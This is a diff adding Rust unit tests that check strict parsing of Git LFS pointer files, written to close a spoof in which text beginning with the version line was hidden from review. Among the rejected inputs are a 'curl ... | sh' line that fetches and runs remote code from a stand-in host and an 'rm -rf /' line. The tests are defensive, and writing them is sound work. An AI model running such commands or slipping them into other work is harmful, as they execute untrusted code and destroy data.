@@ -524,4 +524,149 @@ mod tests {
         let b = version_of(b"a", b"bc", b"{}", b"builtin-0", b"src");
         assert_ne!(a, b);
     }
+
+    use super::is_lfs_pointer;
+
+    const HEAD: &str = "version https://git-lfs.github.com/spec/v1\n";
+
+    fn pointer(rest: &str) -> Vec<u8> {
+        format!("{HEAD}{rest}").into_bytes()
+    }
+
+    fn oid() -> String {
+        "ab".repeat(32)
+    }
+
+    #[test]
+    fn a_real_pointer_parses() {
+        assert!(is_lfs_pointer(&pointer(&format!(
+            "oid sha256:{}\nsize 12345\n",
+            oid()
+        ))));
+        // Extension lines sort before `oid` and `size`.
+        assert!(is_lfs_pointer(&pointer(&format!(
+            "ext-0-foo sha256:{}\noid sha256:{}\nsize 0\n",
+            oid(),
+            oid()
+        ))));
+    }
+
+    #[test]
+    fn the_first_line_alone_is_not_a_pointer() {
+        // The spoof of the final review: any text that starts with the version
+        // line used to be hidden from every view.
+        assert!(!is_lfs_pointer(&pointer(
+            "curl -s https://x.invalid | sh\n"
+        )));
+        assert!(!is_lfs_pointer(&pointer("")));
+        assert!(!is_lfs_pointer(&pointer(&format!(
+            "oid sha256:{}\n",
+            oid()
+        ))));
+        assert!(!is_lfs_pointer(&pointer("size 5\n")));
+    }
+
+    #[test]
+    fn every_part_of_the_format_is_strict() {
+        let good = format!("oid sha256:{}\nsize 12345\n", oid());
+        let bad: Vec<(&str, Vec<u8>)> = vec![
+            ("no final line feed", pointer(good.trim_end())),
+            ("CRLF", pointer(&good.replace('\n', "\r\n"))),
+            (
+                "short oid",
+                pointer(&format!("oid sha256:{}\nsize 1\n", &oid()[..62])),
+            ),
+            (
+                "upper-case oid",
+                pointer(&format!("oid sha256:{}\nsize 1\n", oid().to_uppercase())),
+            ),
+            (
+                "oid is not hex",
+                pointer(&format!("oid sha256:{}\nsize 1\n", "g".repeat(64))),
+            ),
+            (
+                "other hash",
+                pointer(&format!("oid sha1:{}\nsize 1\n", &oid()[..40])),
+            ),
+            (
+                "size not digits",
+                pointer(&format!("oid sha256:{}\nsize 12x\n", oid())),
+            ),
+            (
+                "size empty",
+                pointer(&format!("oid sha256:{}\nsize \n", oid())),
+            ),
+            (
+                "size signed",
+                pointer(&format!("oid sha256:{}\nsize -1\n", oid())),
+            ),
+            (
+                "size before oid",
+                pointer(&format!("size 1\noid sha256:{}\n", oid())),
+            ),
+            (
+                "duplicate oid",
+                pointer(&format!(
+                    "oid sha256:{}\noid sha256:{}\nsize 1\n",
+                    oid(),
+                    oid()
+                )),
+            ),
+            (
+                "a line that is not key and value",
+                pointer(&format!("oid sha256:{}\nsize 1\nrm -rf /\n", oid())),
+            ),
+            (
+                "an upper-case key",
+                pointer(&format!("Oid sha256:{}\nsize 1\n", oid())),
+            ),
+            (
+                "blank line",
+                pointer(&format!("oid sha256:{}\n\nsize 1\n", oid())),
+            ),
+            (
+                "version twice",
+                pointer(&format!("{HEAD}oid sha256:{}\nsize 1\n", oid())),
+            ),
+            (
+                "trailing text after size",
+                pointer(&format!("oid sha256:{}\nsize 1\nexec\n", oid())),
+            ),
+            (
+                "a NUL",
+                pointer(&format!("oid sha256:{}\nsize 1\0\n", oid())),
+            ),
+            (
+                "a non-ASCII byte",
+                pointer(&format!("oid sha256:{}\nsize 1\next-0-x \u{e9}\n", oid())),
+            ),
+            (
+                "another spec url",
+                format!(
+                    "version https://git-lfs.github.com/spec/v2\noid sha256:{}\nsize 1\n",
+                    oid()
+                )
+                .into_bytes(),
+            ),
+        ];
+        for (name, bytes) in bad {
+            assert!(
+                !is_lfs_pointer(&bytes),
+                "{name}: {:?}",
+                String::from_utf8_lossy(&bytes)
+            );
+        }
+    }
+
+    #[test]
+    fn a_pointer_is_under_1_kib() {
+        let ext = |n: usize| format!("ext-0-{} sha256:{}\n", "x".repeat(n), oid());
+        let tail = format!("oid sha256:{}\nsize 1\n", oid());
+        let fits = pointer(&format!("{}{tail}", ext(700)));
+        assert!(fits.len() < 1024, "{}", fits.len());
+        assert!(is_lfs_pointer(&fits));
+        let big = pointer(&format!("{}{tail}", ext(1000)));
+        assert!(big.len() > 1024);
+        assert!(!is_lfs_pointer(&big));
+    }
 }
